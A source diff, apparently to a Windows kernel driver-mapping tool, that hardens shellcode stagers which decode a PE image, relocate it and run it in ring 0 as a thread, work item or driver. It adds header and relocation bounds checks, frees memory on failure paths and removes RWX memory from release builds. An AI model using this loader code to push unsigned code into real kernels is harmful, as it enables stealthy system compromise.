@@ -35,7 +35,7 @@
 #define OB_DRIVER_PREFIX_SIZE       sizeof(OB_DRIVER_PREFIX) - sizeof(WCHAR)
 #define OB_DRIVER_PREFIX_MAXSIZE    sizeof(OB_DRIVER_PREFIX)
 
-#define MAX_BASE_SCIMPORTS_NODBGPRINT 7
+#define MAX_BASE_SCIMPORTS_NODBGPRINT 8
 
 //
 // Import functions for shellcode.
@@ -51,6 +51,7 @@ typedef struct _FUNC_TABLE {
     pfnObReferenceObjectByHandle ObReferenceObjectByHandle;
     pfnObfDereferenceObject ObfDereferenceObject;
     pfnKeSetEvent KeSetEvent;
+    pfnExFreePoolWithTag ExFreePoolWithTag;
 } FUNC_TABLE, * PFUNC_TABLE;
 
 //
@@ -97,6 +98,99 @@ C_ASSERT(BOOTSTRAPCODE_SIZE_V1 > 0);
 C_ASSERT(sizeof(SHELLCODE) == SC_MAX_SIZE);
 C_ASSERT(FIELD_OFFSET(SHELLCODE, Tag) == SC_INIT_CODE_SIZE + BOOTSTRAPCODE_SIZE_V1);
 C_ASSERT(FIELD_OFFSET(SHELLCODE, Import) + sizeof(FUNC_TABLE) == SC_MAX_SIZE);
+
+//
+// Limits applied to the payload data taken from the shared section.
+//
+#define SC_MAX_MAPPED_IMAGE     (64 * 1024 * 1024)
+#define SC_MAX_SECTION_VIEW     (128 * 1024 * 1024)
+
+//
+// Inline validation for the kernel stagers.
+//
+// Stagers are copied verbatim into ring 0 and must not reference any helper
+// function, therefore every check is a macro expanded into the routine body.
+// A failed check stores STATUS_INVALID_PARAMETER and jumps to the single
+// ScBail label located before the common cleanup. Early returns are avoided on
+// purpose: ScSizeOfProc() locates the end of a routine by its first ret.
+//
+#define SC_BAIL() \
+    do { \
+        PayloadHeader->IoStatus.Status = STATUS_INVALID_PARAMETER; \
+        goto ScBail; \
+    } while (0)
+
+#define SC_VALIDATE_VIEW(HeaderType) \
+    do { \
+        if (ShellCode->SectionViewSize > SC_MAX_SECTION_VIEW || \
+            ShellCode->SectionViewSize < sizeof(HeaderType) || \
+            rsz == 0 || \
+            rsz > SC_MAX_MAPPED_IMAGE || \
+            ((SIZE_T)rsz > (ShellCode->SectionViewSize - sizeof(HeaderType)))) \
+        { \
+            SC_BAIL(); \
+        } \
+    } while (0)
+
+#define SC_VALIDATE_PE_HEADERS() \
+    do { \
+        if (rsz < sizeof(IMAGE_NT_HEADERS) || \
+            dosh->e_magic != IMAGE_DOS_SIGNATURE || \
+            dosh->e_lfanew < (LONG)sizeof(DWORD) || \
+            ((ULONG)dosh->e_lfanew > (rsz - (ULONG)sizeof(IMAGE_NT_HEADERS))) || \
+            (*(PULONG)(img + dosh->e_lfanew)) != IMAGE_NT_SIGNATURE) \
+        { \
+            SC_BAIL(); \
+        } \
+        fileh = (PIMAGE_FILE_HEADER)(img + sizeof(DWORD) + dosh->e_lfanew); \
+        popth = (PIMAGE_OPTIONAL_HEADER)((PBYTE)fileh + sizeof(IMAGE_FILE_HEADER)); \
+        if (popth->Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC || \
+            popth->SizeOfImage != rsz || \
+            popth->SizeOfImage < sizeof(IMAGE_NT_HEADERS) || \
+            popth->SizeOfImage > SC_MAX_MAPPED_IMAGE || \
+            popth->AddressOfEntryPoint >= popth->SizeOfImage) \
+        { \
+            SC_BAIL(); \
+        } \
+        isz = popth->SizeOfImage; \
+    } while (0)
+
+#define SC_RELOCATE_IMAGE() \
+    do { \
+        if (popth->NumberOfRvaAndSizes > IMAGE_DIRECTORY_ENTRY_BASERELOC) { \
+            off = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress; \
+            rsz = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size; \
+            if (off != 0 || rsz != 0) { \
+                if (off == 0 || rsz == 0 || off > isz || rsz > (isz - off)) \
+                { \
+                    SC_BAIL(); \
+                } \
+                rel = (PIMAGE_BASE_RELOCATION)(img + off); \
+                c = 0; \
+                while (c < rsz) { \
+                    if (rel->SizeOfBlock < sizeof(IMAGE_BASE_RELOCATION) || \
+                        rel->SizeOfBlock > (rsz - c)) \
+                    { \
+                        SC_BAIL(); \
+                    } \
+                    chain = (LPWORD)((PUCHAR)rel + sizeof(IMAGE_BASE_RELOCATION)); \
+                    for (off = sizeof(IMAGE_BASE_RELOCATION); off < rel->SizeOfBlock; off += sizeof(WORD)) { \
+                        ULONG relTarget = rel->VirtualAddress + (*chain & 0x0FFF); \
+                        if (rel->VirtualAddress > isz || relTarget > isz || \
+                            (relTarget + sizeof(ULONG_PTR)) > isz) \
+                        { \
+                            SC_BAIL(); \
+                        } \
+                        if ((*chain >> 12) == IMAGE_REL_BASED_DIR64) \
+                            *(PULONG_PTR)(img + relTarget) += delta; \
+                        chain++; \
+                    } \
+                    c += rel->SizeOfBlock; \
+                    rel = (PIMAGE_BASE_RELOCATION)((PUCHAR)rel + rel->SizeOfBlock); \
+                } \
+            } \
+        } \
+    } while (0)
 
 //
 // Globals used during debug.
@@ -490,11 +584,18 @@ VOID NTAPI ScLoaderRoutineV1(
 
         if (NT_SUCCESS(status)) {
 
+            PayloadHeader = (PAYLOAD_HEADER_V1*)pvSharedSection;
+            PayloadHeader->StageState = KDU_STAGE_RUNNING;
+
             k = ShellCode->Tag;
 
-            PayloadHeader = (PAYLOAD_HEADER_V1*)pvSharedSection;
             rsz = PayloadHeader->ImageSize;
             ptr = (PUCHAR)pvSharedSection + sizeof(PAYLOAD_HEADER_V1);
+
+            //
+            // Validate untrusted payload length before touching the view.
+            //
+            SC_VALIDATE_VIEW(PAYLOAD_HEADER_V1);
 
             while (rsz--) {
                 *ptr ^= k;
@@ -504,16 +605,15 @@ VOID NTAPI ScLoaderRoutineV1(
 
             img = (ULONG_PTR)pvSharedSection + sizeof(PAYLOAD_HEADER_V1);
             dosh = (PIMAGE_DOS_HEADER)img;
-            fileh = (PIMAGE_FILE_HEADER)(img + sizeof(DWORD) + dosh->e_lfanew);
-            popth = (PIMAGE_OPTIONAL_HEADER)((PBYTE)fileh + sizeof(IMAGE_FILE_HEADER));
-            isz = popth->SizeOfImage;
+
+            SC_VALIDATE_PE_HEADERS();
 
             //
             // Allocate memory for mapped image.
             //
             rawExAlloc = ShellCode->Import.ExAllocatePoolWithTag(
                 NonPagedPool,
-                isz + PAGE_SIZE,
+                (SIZE_T)isz + PAGE_SIZE,
                 ShellCode->Tag);
 
             if (rawExAlloc) {
@@ -522,25 +622,9 @@ VOID NTAPI ScLoaderRoutineV1(
                 delta = exbuffer - popth->ImageBase;
 
                 //
-                // Relocate image.
+                // Validate and apply relocations.
                 //
-                if (popth->NumberOfRvaAndSizes > IMAGE_DIRECTORY_ENTRY_BASERELOC) {
-                    off = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress;
-                    rsz = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size;
-                    if (off && rsz && off + rsz <= isz) {
-                        rel = (PIMAGE_BASE_RELOCATION)(img + off);
-                        c = 0;
-                        while (c < rsz) {
-                            chain = (LPWORD)((PUCHAR)rel + sizeof(IMAGE_BASE_RELOCATION));
-                            for (off = sizeof(IMAGE_BASE_RELOCATION); off < rel->SizeOfBlock; off += sizeof(WORD), chain++) {
-                                if ((*chain >> 12) == IMAGE_REL_BASED_DIR64)
-                                    *(PULONG_PTR)(img + rel->VirtualAddress + (*chain & 0x0FFF)) += delta;
-                            }
-                            c += rel->SizeOfBlock;
-                            rel = (PIMAGE_BASE_RELOCATION)((PUCHAR)rel + rel->SizeOfBlock);
-                        }
-                    }
-                }
+                SC_RELOCATE_IMAGE();
 
                 //
                 // Copy image to allocated buffer. We can't use any fancy memcpy stuff here.
@@ -561,8 +645,15 @@ VOID NTAPI ScLoaderRoutineV1(
                     (PKSTART_ROUTINE)(exbuffer + popth->AddressOfEntryPoint), 
                     NULL);
 
-                if (NT_SUCCESS(status))
+                if (NT_SUCCESS(status)) {
                     PayloadHeader->ZwClose(hThread);
+                }
+                else {
+                    //
+                    // Thread was never created, the image buffer is unreferenced.
+                    //
+                    ShellCode->Import.ExFreePoolWithTag(rawExAlloc, ShellCode->Tag);
+                }
 
                 //
                 // Save result.
@@ -570,6 +661,13 @@ VOID NTAPI ScLoaderRoutineV1(
                 PayloadHeader->IoStatus.Status = status;
 
             } //ExAllocatePoolWithTag(rawExAlloc)
+
+        ScBail:
+            //
+            // Single exit of the processing block, reached both on success and
+            // on a failed validation (see SC_BAIL). No early ret on purpose.
+            //
+            PayloadHeader->StageState = KDU_STAGE_DONE;
 
             ShellCode->Import.ZwUnmapViewOfSection(NtCurrentProcess(),
                 pvSharedSection);
@@ -645,6 +743,7 @@ NTSTATUS NTAPI ScDispatchRoutineV3(
     POBJECT_TYPE*                   ppSecType;
     OBJECT_ATTRIBUTES               objectAttributes;
     UNICODE_STRING                  driverName, regPath;
+    BOOL                            bKeepImage;
 
 #ifdef ENABLE_DBGPRINT
     CHAR                            szFormat1[] = { 'S', '%', 'l', 'x', 0 };
@@ -687,11 +786,19 @@ NTSTATUS NTAPI ScDispatchRoutineV3(
 
             if (NT_SUCCESS(status)) {
 
+                PayloadHeader = (PAYLOAD_HEADER_V3*)pvSharedSection;
+                PayloadHeader->StageState = KDU_STAGE_RUNNING;
+                bKeepImage = FALSE;
+
                 k = ShellCode->Tag;
 
-                PayloadHeader = (PAYLOAD_HEADER_V3*)pvSharedSection;
                 rsz = PayloadHeader->ImageSize;
                 ptr = (PUCHAR)pvSharedSection + sizeof(PAYLOAD_HEADER_V3);
+
+                //
+                // Validate untrusted payload length before touching the view.
+                //
+                SC_VALIDATE_VIEW(PAYLOAD_HEADER_V3);
 
                 while (rsz--) {
                     *ptr ^= k;
@@ -701,16 +808,15 @@ NTSTATUS NTAPI ScDispatchRoutineV3(
 
                 img = (ULONG_PTR)pvSharedSection + sizeof(PAYLOAD_HEADER_V3);
                 dosh = (PIMAGE_DOS_HEADER)img;
-                fileh = (PIMAGE_FILE_HEADER)(img + sizeof(DWORD) + dosh->e_lfanew);
-                popth = (PIMAGE_OPTIONAL_HEADER)((PBYTE)fileh + sizeof(IMAGE_FILE_HEADER));
-                isz = popth->SizeOfImage;
+
+                SC_VALIDATE_PE_HEADERS();
 
                 //
                 // Allocate memory for mapped image.
                 //
                 rawExAlloc = ShellCode->Import.ExAllocatePoolWithTag(
                     NonPagedPool,
-                    isz + PAGE_SIZE,
+                    (SIZE_T)isz + PAGE_SIZE,
                     ShellCode->Tag);
 
                 if (rawExAlloc) {
@@ -719,25 +825,9 @@ NTSTATUS NTAPI ScDispatchRoutineV3(
                     delta = exbuffer - popth->ImageBase;
 
                     //
-                    // Relocate image.
+                    // Validate and apply relocations.
                     //
-                    if (popth->NumberOfRvaAndSizes > IMAGE_DIRECTORY_ENTRY_BASERELOC) {
-                        off = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress;
-                        rsz = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size;
-                        if (off && rsz && off + rsz <= isz) {
-                            rel = (PIMAGE_BASE_RELOCATION)(img + off);
-                            c = 0;
-                            while (c < rsz) {
-                                chain = (LPWORD)((PUCHAR)rel + sizeof(IMAGE_BASE_RELOCATION));
-                                for (off = sizeof(IMAGE_BASE_RELOCATION); off < rel->SizeOfBlock; off += sizeof(WORD), chain++) {
-                                    if ((*chain >> 12) == IMAGE_REL_BASED_DIR64)
-                                        *(PULONG_PTR)(img + rel->VirtualAddress + (*chain & 0x0FFF)) += delta;
-                                }
-                                c += rel->SizeOfBlock;
-                                rel = (PIMAGE_BASE_RELOCATION)((PUCHAR)rel + rel->SizeOfBlock);
-                            }
-                        }
-                    }
+                    SC_RELOCATE_IMAGE();
 
                     //
                     // Copy image to allocated buffer. We can't use any fancy memcpy stuff here.
@@ -753,8 +843,14 @@ NTSTATUS NTAPI ScDispatchRoutineV3(
                     driverName.Length = PayloadHeader->ObjectName.Length;
                     driverName.MaximumLength = PayloadHeader->ObjectName.MaximumLength;
 
+                    //
+                    // Do not create a permanent object: a permanent \Driver\...
+                    // object can never be deleted and stays enumerable until
+                    // reboot. The reference taken below keeps it alive for as
+                    // long as the driver is loaded.
+                    //
                     InitializeObjectAttributes(&objectAttributes, &driverName, 
-                        OBJ_PERMANENT | OBJ_CASE_INSENSITIVE, NULL, NULL);
+                        OBJ_CASE_INSENSITIVE, NULL, NULL);
 
                     //
                     // We cannot use IoCreateDriver here as it supply DriverEntry with NULL as registry path.
@@ -840,14 +936,26 @@ NTSTATUS NTAPI ScDispatchRoutineV3(
                                     &regPath);
 #endif
 
-                                //
-                                // Driver initialization failed, get rid of driver object.
-                                //
-                                if (!NT_SUCCESS(status)) {
+                                if (NT_SUCCESS(status)) {
 
+                                    //
+                                    // The driver initialized successfully, mark the
+                                    // object temporary so it is deleted once the
+                                    // driver releases its own references. Our
+                                    // reference is intentionally kept: it keeps the
+                                    // driver loaded.
+                                    //
+                                    PayloadHeader->ObMakeTemporaryObject(driverObject);
+                                    bKeepImage = TRUE;
+
+                                }
+                                else {
+                                    //
+                                    // Driver initialization failed, get rid of the
+                                    // driver object and reclaim the mapped image.
+                                    //
                                     PayloadHeader->ObMakeTemporaryObject(driverObject);
                                     ShellCode->Import.ObfDereferenceObject(driverObject);
-
                                 }
 
                             } else {
@@ -882,6 +990,13 @@ NTSTATUS NTAPI ScDispatchRoutineV3(
                         //
                     }
 #endif
+
+                    //
+                    // Reclaim the mapped image unless a running driver owns it.
+                    //
+                    if (!bKeepImage)
+                        ShellCode->Import.ExFreePoolWithTag(rawExAlloc, ShellCode->Tag);
+
                     //
                     // Save result.
                     //
@@ -893,6 +1008,13 @@ NTSTATUS NTAPI ScDispatchRoutineV3(
                     DeviceObject->SectorSize = 512;
 
                 } //ExAllocatePoolWithTag(rawExAlloc)
+
+            ScBail:
+                //
+                // Single exit of the processing block, reached both on success
+                // and on a failed validation (see SC_BAIL).
+                //
+                PayloadHeader->StageState = KDU_STAGE_DONE;
 
                 ShellCode->Import.ZwUnmapViewOfSection(NtCurrentProcess(),
                     pvSharedSection);
@@ -1002,11 +1124,18 @@ NTSTATUS NTAPI ScDispatchRoutineV2(
 
             if (NT_SUCCESS(status)) {
 
+                PayloadHeader = (PAYLOAD_HEADER_V2*)pvSharedSection;
+                PayloadHeader->StageState = KDU_STAGE_RUNNING;
+
                 k = ShellCode->Tag;
 
-                PayloadHeader = (PAYLOAD_HEADER_V2*)pvSharedSection;
                 rsz = PayloadHeader->ImageSize;
                 ptr = (PUCHAR)pvSharedSection + sizeof(PAYLOAD_HEADER_V2);
+
+                //
+                // Validate untrusted payload length before touching the view.
+                //
+                SC_VALIDATE_VIEW(PAYLOAD_HEADER_V2);
 
                 while (rsz--) {
                     *ptr ^= k;
@@ -1016,16 +1145,15 @@ NTSTATUS NTAPI ScDispatchRoutineV2(
 
                 img = (ULONG_PTR)pvSharedSection + sizeof(PAYLOAD_HEADER_V2);
                 dosh = (PIMAGE_DOS_HEADER)img;
-                fileh = (PIMAGE_FILE_HEADER)(img + sizeof(DWORD) + dosh->e_lfanew);
-                popth = (PIMAGE_OPTIONAL_HEADER)((PBYTE)fileh + sizeof(IMAGE_FILE_HEADER));
-                isz = popth->SizeOfImage;
+
+                SC_VALIDATE_PE_HEADERS();
 
                 //
                 // Allocate memory for mapped image.
                 //
                 rawExAlloc = ShellCode->Import.ExAllocatePoolWithTag(
                     NonPagedPool,
-                    isz + PAGE_SIZE,
+                    (SIZE_T)isz + PAGE_SIZE,
                     ShellCode->Tag);
 
                 if (rawExAlloc) {
@@ -1034,25 +1162,9 @@ NTSTATUS NTAPI ScDispatchRoutineV2(
                     delta = exbuffer - popth->ImageBase;
 
                     //
-                    // Relocate image.
+                    // Validate and apply relocations.
                     //
-                    if (popth->NumberOfRvaAndSizes > IMAGE_DIRECTORY_ENTRY_BASERELOC) {
-                        off = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress;
-                        rsz = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size;
-                        if (off && rsz && off + rsz <= isz) {
-                            rel = (PIMAGE_BASE_RELOCATION)(img + off);
-                            c = 0;
-                            while (c < rsz) {
-                                chain = (LPWORD)((PUCHAR)rel + sizeof(IMAGE_BASE_RELOCATION));
-                                for (off = sizeof(IMAGE_BASE_RELOCATION); off < rel->SizeOfBlock; off += sizeof(WORD), chain++) {
-                                    if ((*chain >> 12) == IMAGE_REL_BASED_DIR64)
-                                        *(PULONG_PTR)(img + rel->VirtualAddress + (*chain & 0x0FFF)) += delta;
-                                }
-                                c += rel->SizeOfBlock;
-                                rel = (PIMAGE_BASE_RELOCATION)((PUCHAR)rel + rel->SizeOfBlock);
-                            }
-                        }
-                    }
+                    SC_RELOCATE_IMAGE();
 
 
                     //
@@ -1081,6 +1193,12 @@ NTSTATUS NTAPI ScDispatchRoutineV2(
                         PayloadHeader->IoStatus.Information = (ULONG_PTR)WorkItem;
                         PayloadHeader->IoStatus.Status = STATUS_SUCCESS;
                     }
+                    else {
+                        //
+                        // Worker was never queued, the image buffer is unreferenced.
+                        //
+                        ShellCode->Import.ExFreePoolWithTag(rawExAlloc, ShellCode->Tag);
+                    }
 
 
                     //
@@ -1089,6 +1207,13 @@ NTSTATUS NTAPI ScDispatchRoutineV2(
                     DeviceObject->SectorSize = 512;
 
                 } //ExAllocatePoolWithTag(rawExAlloc)
+
+            ScBail:
+                //
+                // Single exit of the processing block, reached both on success
+                // and on a failed validation (see SC_BAIL).
+                //
+                PayloadHeader->StageState = KDU_STAGE_DONE;
 
                 ShellCode->Import.ZwUnmapViewOfSection(NtCurrentProcess(),
                     pvSharedSection);
@@ -1198,11 +1323,18 @@ NTSTATUS NTAPI ScDispatchRoutineV1(
 
             if (NT_SUCCESS(status)) {
 
+                PayloadHeader = (PAYLOAD_HEADER_V1*)pvSharedSection;
+                PayloadHeader->StageState = KDU_STAGE_RUNNING;
+
                 k = ShellCode->Tag;
 
-                PayloadHeader = (PAYLOAD_HEADER_V1*)pvSharedSection;
                 rsz = PayloadHeader->ImageSize;
                 ptr = (PUCHAR)pvSharedSection + sizeof(PAYLOAD_HEADER_V1);
+
+                //
+                // Validate untrusted payload length before touching the view.
+                //
+                SC_VALIDATE_VIEW(PAYLOAD_HEADER_V1);
 
                 while (rsz--) {
                     *ptr ^= k;
@@ -1212,16 +1344,15 @@ NTSTATUS NTAPI ScDispatchRoutineV1(
 
                 img = (ULONG_PTR)pvSharedSection + sizeof(PAYLOAD_HEADER_V1);
                 dosh = (PIMAGE_DOS_HEADER)img;
-                fileh = (PIMAGE_FILE_HEADER)(img + sizeof(DWORD) + dosh->e_lfanew);
-                popth = (PIMAGE_OPTIONAL_HEADER)((PBYTE)fileh + sizeof(IMAGE_FILE_HEADER));
-                isz = popth->SizeOfImage;
+
+                SC_VALIDATE_PE_HEADERS();
 
                 //
                 // Allocate memory for mapped image.
                 //
                 rawExAlloc = ShellCode->Import.ExAllocatePoolWithTag(
                     NonPagedPool,
-                    isz + PAGE_SIZE,
+                    (SIZE_T)isz + PAGE_SIZE,
                     ShellCode->Tag);
 
                 if (rawExAlloc) {
@@ -1230,25 +1361,9 @@ NTSTATUS NTAPI ScDispatchRoutineV1(
                     delta = exbuffer - popth->ImageBase;
 
                     //
-                    // Relocate image.
+                    // Validate and apply relocations.
                     //
-                    if (popth->NumberOfRvaAndSizes > IMAGE_DIRECTORY_ENTRY_BASERELOC) {
-                        off = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress;
-                        rsz = popth->DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size;
-                        if (off && rsz && off + rsz <= isz) {
-                            rel = (PIMAGE_BASE_RELOCATION)(img + off);
-                            c = 0;
-                            while (c < rsz) {
-                                chain = (LPWORD)((PUCHAR)rel + sizeof(IMAGE_BASE_RELOCATION));
-                                for (off = sizeof(IMAGE_BASE_RELOCATION); off < rel->SizeOfBlock; off += sizeof(WORD), chain++) {
-                                    if ((*chain >> 12) == IMAGE_REL_BASED_DIR64)
-                                        *(PULONG_PTR)(img + rel->VirtualAddress + (*chain & 0x0FFF)) += delta;
-                                }
-                                c += rel->SizeOfBlock;
-                                rel = (PIMAGE_BASE_RELOCATION)((PUCHAR)rel + rel->SizeOfBlock);
-                            }
-                        }
-                    }
+                    SC_RELOCATE_IMAGE();
 
                     //
                     // Copy image to allocated buffer. We can't use any fancy memcpy stuff here.
@@ -1264,8 +1379,15 @@ NTSTATUS NTAPI ScDispatchRoutineV1(
                     status = PayloadHeader->PsCreateSystemThread(&hThread, THREAD_ALL_ACCESS, &obja, NULL, NULL,
                         (PKSTART_ROUTINE)(exbuffer + popth->AddressOfEntryPoint), NULL);
 
-                    if (NT_SUCCESS(status))
+                    if (NT_SUCCESS(status)) {
                         PayloadHeader->ZwClose(hThread);
+                    }
+                    else {
+                        //
+                        // Thread was never created, the image buffer is unreferenced.
+                        //
+                        ShellCode->Import.ExFreePoolWithTag(rawExAlloc, ShellCode->Tag);
+                    }
 
                     //
                     // Save result.
@@ -1278,6 +1400,13 @@ NTSTATUS NTAPI ScDispatchRoutineV1(
                     DeviceObject->SectorSize = 512;
 
                 } //ExAllocatePoolWithTag(rawExAlloc)
+
+            ScBail:
+                //
+                // Single exit of the processing block, reached both on success
+                // and on a failed validation (see SC_BAIL).
+                //
+                PayloadHeader->StageState = KDU_STAGE_DONE;
 
                 ShellCode->Import.ZwUnmapViewOfSection(NtCurrentProcess(),
                     pvSharedSection);
@@ -1374,12 +1503,48 @@ ULONG ScSizeOfProc(
     UCHAR* p;
     hde64s  hs;
 
+    ULONG_PTR ImageBase = 0;
+    ULONG_PTR FunctionBegin, FunctionEnd;
+    PRUNTIME_FUNCTION FunctionEntry;
+
+    if (FunctionPtr == NULL)
+        return 0;
+
+    //
+    // Prefer the exception directory: it yields the exact function range and
+    // does not truncate at a ret placed inside the body. A truncated copy would
+    // silently inject half of the stager into the kernel.
+    //
+    FunctionEntry = RtlLookupFunctionEntry((DWORD64)FunctionPtr, &ImageBase, NULL);
+    if (FunctionEntry != NULL && FunctionEntry->EndAddress > FunctionEntry->BeginAddress) {
+
+        FunctionBegin = ImageBase + FunctionEntry->BeginAddress;
+        FunctionEnd = ImageBase + FunctionEntry->EndAddress;
+
+        if ((ULONG_PTR)FunctionPtr >= FunctionBegin && (ULONG_PTR)FunctionPtr < FunctionEnd) {
+            c = (ULONG)(FunctionEnd - (ULONG_PTR)FunctionPtr);
+
+            //
+            // Only trust the range when it ends on a ret. A hot/cold split
+            // would give a range that stops before the real epilogue.
+            //
+            if (c >= sizeof(DWORD) && FunctionPtr[c - 1] == 0xC3)
+                return c;
+        }
+    }
+
+    //
+    // Fallback for functions without unwind data: scan up to the first ret.
+    //
+    c = 0;
     __try {
 
         do {
             p = FunctionPtr + c;
             hde64_disasm(p, &hs);
             if (hs.flags & F_ERROR)
+                break;
+            if (hs.len == 0)
                 break;
             c += hs.len;
 
@@ -1389,6 +1554,10 @@ ULONG ScSizeOfProc(
     __except (EXCEPTION_EXECUTE_HANDLER) {
         return 0;
     }
+
+    if (c < sizeof(DWORD))
+        return 0;
+
     return c;
 }
 
@@ -1526,6 +1695,7 @@ BOOL ScBuildShellImportDebug(
         ShellCode->Import.DbgPrint = DbgPrintTest;
 #endif
         ShellCode->Import.ExAllocatePoolWithTag = &ExAllocatePoolWithTagTest;
+        ShellCode->Import.ExFreePoolWithTag = &ExFreePoolWithTagTest;
         ShellCode->Import.ZwMapViewOfSection = &NtMapViewOfSection;
         ShellCode->Import.ZwUnmapViewOfSection = &NtUnmapViewOfSection;
         ShellCode->Import.IofCompleteRequest = &IofCompleteRequestTest;
@@ -1575,7 +1745,8 @@ BOOL ScBuildShellImport(
         "ZwUnmapViewOfSection",
         "ObReferenceObjectByHandle",
         "ObfDereferenceObject",
-        "KeSetEvent"
+        "KeSetEvent",
+        "ExFreePoolWithTag"
     };
 
     UNREFERENCED_PARAMETER(ScVersion);
@@ -1867,20 +2038,40 @@ PVOID ScAllocate(
     }
 
     procSize = ScSizeOfProc(procPtr);
+    if (procSize == 0) {
+
+        supPrintfEvent(kduEventError,
+            "[!] Cannot determine bootstrap code size, abort\r\n");
+
+        return NULL;
+    }
+
     if (procSize > bootstrapSize) {
 
-#ifndef _DEBUG
+        //
+        // Failing here is the only safe option in every configuration: the
+        // copy below targets a fixed size BootstrapCode array.
+        //
         supPrintfEvent(kduEventError,
             "[!] Bootstrap code size 0x%lX exceeds limit 0x%lX, abort\r\n",
             procSize,
             bootstrapSize);
+
         return NULL;
-#endif
     }
+
+    //
+    // The buffer is only ever copied from in user mode; executing it is done by
+    // the debug self-test only. Do not leave RWX memory around in release.
+    //
+    DWORD flProtect = PAGE_READWRITE;
+#ifdef _DEBUG
+    flProtect = PAGE_EXECUTE_READWRITE;
+#endif
 
     pvShellCode = (SHELLCODE*)supAllocateLockedMemory(scSize,
         MEM_RESERVE | MEM_COMMIT,
-        PAGE_EXECUTE_READWRITE);
+        flProtect);
 
     if (pvShellCode == NULL)
         return NULL;
